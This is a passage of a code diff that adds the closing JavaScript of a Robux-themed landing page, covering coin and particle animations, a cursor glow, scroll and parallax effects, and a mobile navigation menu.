+    el.style.setProperty("--peak", c.peak);
+
+    const inner = document.createElement("div");
+    inner.className = "rbx-coin-inner";
+
+    const svg = document.createElementNS(svgNS, "svg");
+    svg.setAttribute("viewBox", "0 0 120 120");
+    const use = document.createElementNS(svgNS, "use");
+    use.setAttribute("href", "#robux-emblem");
+    svg.appendChild(use);
+
+    inner.appendChild(svg);
+    el.appendChild(inner);
+    frag.appendChild(el);
+  });
+  field.appendChild(frag);
+})();
+
+(function initParticles(){
+  const canvas = $("particles-canvas");
+  if (!canvas || prefersReduced) return;
+  const ctx = canvas.getContext("2d");
+  if (!ctx) return;
+
+  let w = canvas.width = window.innerWidth;
+  let h = canvas.height = window.innerHeight;
+  const count = Math.min(42, Math.floor((w * h) / 38000));
+  const dots = Array.from({length: Math.max(16, count)}, () => ({
+    x: Math.random() * w,
+    y: Math.random() * h,
+    r: 1 + Math.random() * 2.1,
+    vx: (Math.random() - .5) * .28,
+    vy: -(.15 + Math.random() * .42),
+    a: .2 + Math.random() * .55
+  }));
+
+  let rafId = null;
+  function tick(){
+    ctx.clearRect(0, 0, w, h);
+    for (const d of dots){
+      d.x += d.vx;
+      d.y += d.vy;
+      if (d.y < -10){ d.y = h + 10; d.x = Math.random() * w; }
+      if (d.x < -10) d.x = w + 10;
+      if (d.x > w + 10) d.x = -10;
+
+      ctx.beginPath();
+      ctx.arc(d.x, d.y, d.r, 0, Math.PI * 2);
+      ctx.fillStyle = `rgba(34, 255, 136, ${d.a})`;
+      ctx.fill();
+    }
+    rafId = requestAnimationFrame(tick);
+  }
+
+  window.addEventListener("resize", () => {
+    w = canvas.width = window.innerWidth;
+    h = canvas.height = window.innerHeight;
+  }, {passive:true});
+
+  document.addEventListener("visibilitychange", () => {
+    if (document.hidden && rafId){ cancelAnimationFrame(rafId); rafId = null; }
+    else if (!document.hidden && !rafId){ rafId = requestAnimationFrame(tick); }
+  });
+
+  rafId = requestAnimationFrame(tick);
+})();
+
+const glowEl = $("cursor-glow");
+let mouseX = window.innerWidth * .5;
+let mouseY = window.innerHeight * .3;
+let curX = mouseX;
+let curY = mouseY;
+
+if (!prefersReduced){
+  window.addEventListener("pointermove", (e) => {
+    mouseX = e.clientX;
+    mouseY = e.clientY;
+  }, {passive:true});
+
+  (function followCursor(){
+    curX += (mouseX - curX) * .14;
+    curY += (mouseY - curY) * .14;
+    if (glowEl){
+      glowEl.style.transform = `translate3d(${curX - 210}px, ${curY - 210}px, 0)`;
+    }
+    requestAnimationFrame(followCursor);
+  })();
+}
+
+document.querySelectorAll(".feat-card").forEach(card => {
+  card.addEventListener("pointermove", (e) => {
+    const rect = card.getBoundingClientRect();
+    card.style.setProperty("--card-x", (e.clientX - rect.left) + "px");
+    card.style.setProperty("--card-y", (e.clientY - rect.top) + "px");
+  }, {passive:true});
+});
+
+const backTop = $("back-top");
+const siteHeader = $("site-header");
+const parallaxItems = document.querySelectorAll("[data-parallax]");
+
+window.addEventListener("scroll", () => {
+  const scrollTop = window.scrollY;
+  const docHeight = document.documentElement.scrollHeight - window.innerHeight;
+  const pct = docHeight > 0 ? (scrollTop / docHeight) * 100 : 0;
+  const bar = document.querySelector("#scroll-progress span");
+  if (bar) bar.style.width = pct + "%";
+  if (backTop) backTop.classList.toggle("visible", scrollTop > 380);
+  if (siteHeader) siteHeader.classList.toggle("scrolled", scrollTop > 24);
+
+  if (!prefersReduced && scrollTop < window.innerHeight * 1.4){
+    parallaxItems.forEach(el => {
+      const factor = parseFloat(el.getAttribute("data-parallax")) || 0;
+      el.style.transform = `translate3d(0, ${(scrollTop * factor).toFixed(1)}px, 0)`;
+    });
+  }
+}, {passive:true});
+
+backTop?.addEventListener("click", () => window.scrollTo({ top: 0, behavior: "smooth" }));
+
+const revealEls = document.querySelectorAll(".reveal");
+if ("IntersectionObserver" in window && !prefersReduced){
+  const observer = new IntersectionObserver((entries) => {
+    entries.forEach(entry => {
+      if (entry.isIntersecting){
+        entry.target.classList.add("is-visible");
+        observer.unobserve(entry.target);
+      }
+    });
+  }, {threshold: 0.12, rootMargin: "0px 0px -30px 0px"});
+  revealEls.forEach(el => observer.observe(el));
+} else {
+  revealEls.forEach(el => el.classList.add("is-visible"));
+}
+
+const burgerBtn = $("burger-btn");
+const navLinks = $("nav-links");
+burgerBtn?.addEventListener("click", () => {
+  const isOpen = navLinks?.classList.toggle("open");
+  burgerBtn.setAttribute("aria-expanded", String(Boolean(isOpen)));
+});
+navLinks?.querySelectorAll("a").forEach(link => {
+  link.addEventListener("click", () => {
+    navLinks.classList.remove("open");
+    burgerBtn?.setAttribute("aria-expanded", "false");
+  });
+});
+</script>
+</body>
+</html>
